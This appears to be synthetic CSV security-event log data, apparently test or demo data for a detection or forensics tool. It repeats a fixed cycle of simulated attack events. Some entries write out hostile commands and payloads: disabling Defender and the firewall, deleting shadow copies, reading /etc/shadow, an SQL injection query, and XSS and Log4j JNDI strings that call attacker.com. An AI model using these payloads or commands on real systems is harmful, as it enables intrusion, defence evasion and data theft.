+2026-07-30 14:54:31,USB Malware Execution,analyst,AutoRun execution of BadUSB payload autorun.inf spawning Trojan.exe [Seq-210],127.0.0.1,127.0.0.1
+2026-07-30 14:56:30,Windows Defender Disabled,Administrator,Set-MpPreference -DisableRealtimeMonitoring $true executed by Administrator [Seq-211],127.0.0.1,127.0.0.1
+2026-07-30 14:58:29,Security Log Cleared,Administrator,Windows Security Audit Log event 1102: Log was cleared by Administrator [Seq-212],127.0.0.1,127.0.0.1
+2026-07-30 15:00:28,Firewall Disabled,SYSTEM,netsh advfirewall set allprofiles state off command executed [Seq-213],127.0.0.1,127.0.0.1
+2026-07-30 15:02:27,Privilege Escalation,root,Sudo execution: sudo /bin/bash granting root shell access to unprivileged session [Seq-214],127.0.0.1,127.0.0.1
+2026-07-30 15:04:26,Shadow File Tampering,root,Access to sensitive password file: cat /etc/shadow by root [Seq-215],127.0.0.1,127.0.0.1
+2026-07-30 15:06:25,Credential Theft LSASS Dump,SYSTEM,Process LSASS memory access read request by untrusted binary mimikatz.exe [Seq-216],127.0.0.1,127.0.0.1
+2026-07-30 15:08:24,Process Injection,SYSTEM,VirtualAlloc unbacked memory region injected into svchost.exe (PID 1284) [Seq-217],127.0.0.1,127.0.0.1
+2026-07-30 15:10:23,Trojan Payload Execution,SYSTEM,Trojan.Win32.Agent binary executed from C:\Users\Public\payload.exe [Seq-218],127.0.0.1,127.0.0.1
+2026-07-30 15:12:22,Spyware Activity,dhruva,Keylogger driver HookKeybd.sys capturing active keystrokes [Seq-219],127.0.0.1,127.0.0.1
+2026-07-30 15:14:21,Worm Propagation,SYSTEM,Worm network scanning probing port 445 (SMB EternalBlue exploit) [Seq-220],192.168.1.100,192.168.1.254
+2026-07-30 15:16:20,Rootkit Kernel Hook,Kernel,Direct Kernel Object Manipulation (DKOM) detected in System Service Descriptor Table [Seq-221],127.0.0.1,127.0.0.1
+2026-07-30 15:18:19,Registry Run Key Added,SYSTEM,Autostart Registry Modified: HKLM\Software\Microsoft\Windows\CurrentVersion\Run\BackdoorPayload [Seq-222],127.0.0.1,127.0.0.1
+2026-07-30 15:20:18,Service Installation,SYSTEM,New Windows Service Installed: Name=PwnService Path=C:\Windows\Temp\payload.exe [Seq-223],127.0.0.1,127.0.0.1
+2026-07-30 15:22:17,Suspicious Scheduled Task,SYSTEM,Schtasks created task \Microsoft\Windows\MaintenanceScript executing backdoor.bat [Seq-224],127.0.0.1,127.0.0.1
+2026-07-30 15:24:16,Lateral Movement RDP,root,Outbound RDP session initiated from DFIR-NODE-01 to Domain Controller SRV-DC-01 [Seq-225],192.168.1.100,10.0.0.12
+2026-07-30 15:26:15,Insider Threat Data Access,finance_user,Mass download of confidential customer financial database records [Seq-226],192.168.1.100,10.0.0.50
+2026-07-30 15:28:14,Reverse Shell C2,SYSTEM,Outbound reverse shell TCP socket connection established to C2 server 185.220.101.5:4444 [Seq-227],192.168.1.100,185.220.101.5
+2026-07-30 15:30:13,Botnet Beaconing,SYSTEM,Periodic HTTP POST beaconing every 60 seconds to C2 botnet domain c2.darknet.com [Seq-228],192.168.1.100,45.33.32.156
+2026-07-30 15:32:12,DNS Tunneling,SYSTEM,High-entropy DNS query for encoded data: b32.exfil.attacker-c2.com [Seq-229],192.168.1.100,8.8.8.8
+2026-07-30 15:34:11,Ransomware Shadow Deletion,SYSTEM,vssadmin.exe delete shadows /all /quiet executed to destroy volume shadow copies [Seq-230],127.0.0.1,127.0.0.1
+2026-07-30 15:36:10,Ransomware File Encryption,SYSTEM,Bulk file extension changes to .locked across drive C:\ [Seq-231],127.0.0.1,127.0.0.1
+2026-07-30 15:38:09,Data Exfiltration HTTPS,SYSTEM,Outbound SSL/TLS exfiltration transfer of 18.5 MB payload exfiltrated_data.zip [Seq-232],192.168.1.100,198.51.100.42
+2026-07-30 15:40:08,TOR Dark Web Access,dhruva,Visit to Darknet marketplace portal http://silkroad3.onion.pet/login [Seq-233],192.168.1.100,185.220.101.5
+2026-07-30 15:42:07,Phishing Web Visit,dhruva,User clicked link to phishing domain http://secure-verify-bank-login.com/auth [Seq-234],192.168.1.100,198.51.100.15
+2026-07-30 15:44:06,Email Attachment Execution,dhruva,Executed malicious email attachment invoice_invoice_2026.pdf.exe [Seq-235],127.0.0.1,127.0.0.1
+2026-07-30 15:46:05,Port Scanning,185.220.101.5,Nmap SYN stealth port scan probing ports 1-65535 on host DFIR-NODE-01 [Seq-236],185.220.101.5,192.168.1.100
+2026-07-30 15:48:04,Firewall Drop Event,185.220.101.5,Perimeter Firewall blocked incoming TCP connection attempt on port 22 [Seq-237],185.220.101.5,192.168.1.100
+2026-07-30 15:50:03,Failed Login Attempt,root,SSH authentication failure for invalid user root from IP 185.220.101.5 [Seq-238],185.220.101.5,192.168.1.100
+2026-07-30 15:52:02,Password Spraying,185.220.101.5,"Password spraying attack targeting accounts admin, postgres, oracle, developer [Seq-239]",185.220.101.5,192.168.1.100
+2026-07-30 15:54:01,Account Lockout,root,User root account locked after 5 consecutive failed login attempts [Seq-240],127.0.0.1,127.0.0.1
+2026-07-30 15:56:00,Successful Login Post Failure,root,SSH login accepted for root from attacker IP 185.220.101.5 after brute force [Seq-241],185.220.101.5,192.168.1.100
+2026-07-30 15:57:59,SQL Injection,185.220.101.5,"HTTP GET request containing SQLi payload: UNION SELECT null, username, password FROM users-- [Seq-242]",185.220.101.5,192.168.1.100
+2026-07-30 15:59:58,Cross Site Scripting (XSS),185.220.101.5,Reflected XSS payload injected: <script>document.location=http://attacker.com/steal?c=cookie</script> [Seq-243],185.220.101.5,192.168.1.100
+2026-07-30 16:01:57,Remote Code Execution (RCE),185.220.101.5,Log4j RCE exploit JNDI lookup attempt: ${jndi:ldap://attacker.com:1389/a} [Seq-244],185.220.101.5,192.168.1.100
+2026-07-30 16:03:56,PowerShell Encrypted Command,SYSTEM,Encoded PowerShell execution: powershell.exe -Enc ExecutionPolicy Bypass -WindowStyle Hidden [Seq-245],127.0.0.1,127.0.0.1
+2026-07-30 16:05:55,Suspicious Process Execution,dhruva,Process cmd.exe spawned payload.exe from C:\Windows\Temp directory [Seq-246],127.0.0.1,127.0.0.1
+2026-07-30 16:07:54,USB Malware Execution,analyst,AutoRun execution of BadUSB payload autorun.inf spawning Trojan.exe [Seq-247],127.0.0.1,127.0.0.1
+2026-07-30 16:09:53,Windows Defender Disabled,Administrator,Set-MpPreference -DisableRealtimeMonitoring $true executed by Administrator [Seq-248],127.0.0.1,127.0.0.1
+2026-07-30 16:11:52,Security Log Cleared,Administrator,Windows Security Audit Log event 1102: Log was cleared by Administrator [Seq-249],127.0.0.1,127.0.0.1
+2026-07-30 16:13:51,Firewall Disabled,SYSTEM,netsh advfirewall set allprofiles state off command executed [Seq-250],127.0.0.1,127.0.0.1
+2026-07-30 16:15:50,Privilege Escalation,root,Sudo execution: sudo /bin/bash granting root shell access to unprivileged session [Seq-251],127.0.0.1,127.0.0.1
+2026-07-30 16:17:49,Shadow File Tampering,root,Access to sensitive password file: cat /etc/shadow by root [Seq-252],127.0.0.1,127.0.0.1
+2026-07-30 16:19:48,Credential Theft LSASS Dump,SYSTEM,Process LSASS memory access read request by untrusted binary mimikatz.exe [Seq-253],127.0.0.1,127.0.0.1
+2026-07-30 16:21:47,Process Injection,SYSTEM,VirtualAlloc unbacked memory region injected into svchost.exe (PID 1284) [Seq-254],127.0.0.1,127.0.0.1
+2026-07-30 16:23:46,Trojan Payload Execution,SYSTEM,Trojan.Win32.Agent binary executed from C:\Users\Public\payload.exe [Seq-255],127.0.0.1,127.0.0.1
+2026-07-30 16:25:45,Spyware Activity,dhruva,Keylogger driver HookKeybd.sys capturing active keystrokes [Seq-256],127.0.0.1,127.0.0.1
+2026-07-30 16:27:44,Worm Propagation,SYSTEM,Worm network scanning probing port 445 (SMB EternalBlue exploit) [Seq-257],192.168.1.100,192.168.1.254
+2026-07-30 16:29:43,Rootkit Kernel Hook,Kernel,Direct Kernel Object Manipulation (DKOM) detected in System Service Descriptor Table [Seq-258],127.0.0.1,127.0.0.1
+2026-07-30 16:31:42,Registry Run Key Added,SYSTEM,Autostart Registry Modified: HKLM\Software\Microsoft\Windows\CurrentVersion\Run\BackdoorPayload [Seq-259],127.0.0.1,127.0.0.1
+2026-07-30 16:33:41,Service Installation,SYSTEM,New Windows Service Installed: Name=PwnService Path=C:\Windows\Temp\payload.exe [Seq-260],127.0.0.1,127.0.0.1
+2026-07-30 16:35:40,Suspicious Scheduled Task,SYSTEM,Schtasks created task \Microsoft\Windows\MaintenanceScript executing backdoor.bat [Seq-261],127.0.0.1,127.0.0.1
+2026-07-30 16:37:39,Lateral Movement RDP,root,Outbound RDP session initiated from DFIR-NODE-01 to Domain Controller SRV-DC-01 [Seq-262],192.168.1.100,10.0.0.12
+2026-07-30 16:39:38,Insider Threat Data Access,finance_user,Mass download of confidential customer financial database records [Seq-263],192.168.1.100,10.0.0.50
+2026-07-30 16:41:37,Reverse Shell C2,SYSTEM,Outbound reverse shell TCP socket connection established to C2 server 185.220.101.5:4444 [Seq-264],192.168.1.100,185.220.101.5
+2026-07-30 16:43:36,Botnet Beaconing,SYSTEM,Periodic HTTP POST beaconing every 60 seconds to C2 botnet domain c2.darknet.com [Seq-265],192.168.1.100,45.33.32.156
+2026-07-30 16:45:35,DNS Tunneling,SYSTEM,High-entropy DNS query for encoded data: b32.exfil.attacker-c2.com [Seq-266],192.168.1.100,8.8.8.8
+2026-07-30 16:47:34,Ransomware Shadow Deletion,SYSTEM,vssadmin.exe delete shadows /all /quiet executed to destroy volume shadow copies [Seq-267],127.0.0.1,127.0.0.1
+2026-07-30 16:49:33,Ransomware File Encryption,SYSTEM,Bulk file extension changes to .locked across drive C:\ [Seq-268],127.0.0.1,127.0.0.1
+2026-07-30 16:51:32,Data Exfiltration HTTPS,SYSTEM,Outbound SSL/TLS exfiltration transfer of 18.5 MB payload exfiltrated_data.zip [Seq-269],192.168.1.100,198.51.100.42
+2026-07-30 16:53:31,TOR Dark Web Access,dhruva,Visit to Darknet marketplace portal http://silkroad3.onion.pet/login [Seq-270],192.168.1.100,185.220.101.5
+2026-07-30 16:55:30,Phishing Web Visit,dhruva,User clicked link to phishing domain http://secure-verify-bank-login.com/auth [Seq-271],192.168.1.100,198.51.100.15
+2026-07-30 16:57:29,Email Attachment Execution,dhruva,Executed malicious email attachment invoice_invoice_2026.pdf.exe [Seq-272],127.0.0.1,127.0.0.1
+2026-07-30 16:59:28,Port Scanning,185.220.101.5,Nmap SYN stealth port scan probing ports 1-65535 on host DFIR-NODE-01 [Seq-273],185.220.101.5,192.168.1.100
+2026-07-30 17:01:27,Firewall Drop Event,185.220.101.5,Perimeter Firewall blocked incoming TCP connection attempt on port 22 [Seq-274],185.220.101.5,192.168.1.100
+2026-07-30 17:03:26,Failed Login Attempt,root,SSH authentication failure for invalid user root from IP 185.220.101.5 [Seq-275],185.220.101.5,192.168.1.100
+2026-07-30 17:05:25,Password Spraying,185.220.101.5,"Password spraying attack targeting accounts admin, postgres, oracle, developer [Seq-276]",185.220.101.5,192.168.1.100
+2026-07-30 17:07:24,Account Lockout,root,User root account locked after 5 consecutive failed login attempts [Seq-277],127.0.0.1,127.0.0.1
+2026-07-30 17:09:23,Successful Login Post Failure,root,SSH login accepted for root from attacker IP 185.220.101.5 after brute force [Seq-278],185.220.101.5,192.168.1.100
+2026-07-30 17:11:22,SQL Injection,185.220.101.5,"HTTP GET request containing SQLi payload: UNION SELECT null, username, password FROM users-- [Seq-279]",185.220.101.5,192.168.1.100
+2026-07-30 17:13:21,Cross Site Scripting (XSS),185.220.101.5,Reflected XSS payload injected: <script>document.location=http://attacker.com/steal?c=cookie</script> [Seq-280],185.220.101.5,192.168.1.100
+2026-07-30 17:15:20,Remote Code Execution (RCE),185.220.101.5,Log4j RCE exploit JNDI lookup attempt: ${jndi:ldap://attacker.com:1389/a} [Seq-281],185.220.101.5,192.168.1.100
+2026-07-30 17:17:19,PowerShell Encrypted Command,SYSTEM,Encoded PowerShell execution: powershell.exe -Enc ExecutionPolicy Bypass -WindowStyle Hidden [Seq-282],127.0.0.1,127.0.0.1
+2026-07-30 17:19:18,Suspicious Process Execution,dhruva,Process cmd.exe spawned payload.exe from C:\Windows\Temp directory [Seq-283],127.0.0.1,127.0.0.1
+2026-07-30 17:21:17,USB Malware Execution,analyst,AutoRun execution of BadUSB payload autorun.inf spawning Trojan.exe [Seq-284],127.0.0.1,127.0.0.1
+2026-07-30 17:23:16,Windows Defender Disabled,Administrator,Set-MpPreference -DisableRealtimeMonitoring $true executed by Administrator [Seq-285],127.0.0.1,127.0.0.1
+2026-07-30 17:25:15,Security Log Cleared,Administrator,Windows Security Audit Log event 1102: Log was cleared by Administrator [Seq-286],127.0.0.1,127.0.0.1
+2026-07-30 17:27:14,Firewall Disabled,SYSTEM,netsh advfirewall set allprofiles state off command executed [Seq-287],127.0.0.1,127.0.0.1
+2026-07-30 17:29:13,Privilege Escalation,root,Sudo execution: sudo /bin/bash granting root shell access to unprivileged session [Seq-288],127.0.0.1,127.0.0.1
+2026-07-30 17:31:12,Shadow File Tampering,root,Access to sensitive password file: cat /etc/shadow by root [Seq-289],127.0.0.1,127.0.0.1
+2026-07-30 17:33:11,Credential Theft LSASS Dump,SYSTEM,Process LSASS memory access read request by untrusted binary mimikatz.exe [Seq-290],127.0.0.1,127.0.0.1
+2026-07-30 17:35:10,Process Injection,SYSTEM,VirtualAlloc unbacked memory region injected into svchost.exe (PID 1284) [Seq-291],127.0.0.1,127.0.0.1
+2026-07-30 17:37:09,Trojan Payload Execution,SYSTEM,Trojan.Win32.Agent binary executed from C:\Users\Public\payload.exe [Seq-292],127.0.0.1,127.0.0.1
+2026-07-30 17:39:08,Spyware Activity,dhruva,Keylogger driver HookKeybd.sys capturing active keystrokes [Seq-293],127.0.0.1,127.0.0.1
+2026-07-30 17:41:07,Worm Propagation,SYSTEM,Worm network scanning probing port 445 (SMB EternalBlue exploit) [Seq-294],192.168.1.100,192.168.1.254
+2026-07-30 17:43:06,Rootkit Kernel Hook,Kernel,Direct Kernel Object Manipulation (DKOM) detected in System Service Descriptor Table [Seq-295],127.0.0.1,127.0.0.1
+2026-07-30 17:45:05,Registry Run Key Added,SYSTEM,Autostart Registry Modified: HKLM\Software\Microsoft\Windows\CurrentVersion\Run\BackdoorPayload [Seq-296],127.0.0.1,127.0.0.1
+2026-07-30 17:47:04,Service Installation,SYSTEM,New Windows Service Installed: Name=PwnService Path=C:\Windows\Temp\payload.exe [Seq-297],127.0.0.1,127.0.0.1
+2026-07-30 17:49:03,Suspicious Scheduled Task,SYSTEM,Schtasks created task \Microsoft\Windows\MaintenanceScript executing backdoor.bat [Seq-298],127.0.0.1,127.0.0.1
+2026-07-30 17:51:02,Lateral Movement RDP,root,Outbound RDP session initiated from DFIR-NODE-01 to Domain Controller SRV-DC-01 [Seq-299],192.168.1.100,10.0.0.12
+2026-07-30 17:53:01,Insider Threat Data Access,finance_user,Mass download of confidential customer financial database records [Seq-300],192.168.1.100,10.0.0.50
+2026-07-30 17:55:00,Reverse Shell C2,SYSTEM,Outbound reverse shell TCP socket connection established to C2 server 185.220.101.5:4444 [Seq-301],192.168.1.100,185.220.101.5
+2026-07-30 17:56:59,Botnet Beaconing,SYSTEM,Periodic HTTP POST beaconing every 60 seconds to C2 botnet domain c2.darknet.com [Seq-302],192.168.1.100,45.33.32.156
+2026-07-30 17:58:58,DNS Tunneling,SYSTEM,High-entropy DNS query for encoded data: b32.exfil.attacker-c2.com [Seq-303],192.168.1.100,8.8.8.8
+2026-07-30 18:00:57,Ransomware Shadow Deletion,SYSTEM,vssadmin.exe delete shadows /all /quiet executed to destroy volume shadow copies [Seq-304],127.0.0.1,127.0.0.1
+2026-07-30 18:02:56,Ransomware File Encryption,SYSTEM,Bulk file extension changes to .locked across drive C:\ [Seq-305],127.0.0.1,127.0.0.1
+2026-07-30 18:04:55,Data Exfiltration HTTPS,SYSTEM,Outbound SSL/TLS exfiltration transfer of 18.5 MB payload exfiltrated_data.zip [Seq-306],192.168.1.100,198.51.100.42
+2026-07-30 18:06:54,TOR Dark Web Access,dhruva,Visit to Darknet marketplace portal http://silkroad3.onion.pet/login [Seq-307],192.168.1.100,185.220.101.5
+2026-07-30 18:08:53,Phishing Web Visit,dhruva,User clicked link to phishing domain http://secure-verify-bank-login.com/auth [Seq-308],192.168.1.100,198.51.100.15
+2026-07-30 18:10:52,Email Attachment Execution,dhruva,Executed malicious email attachment invoice_invoice_2026.pdf.exe [Seq-309],127.0.0.1,127.0.0.1
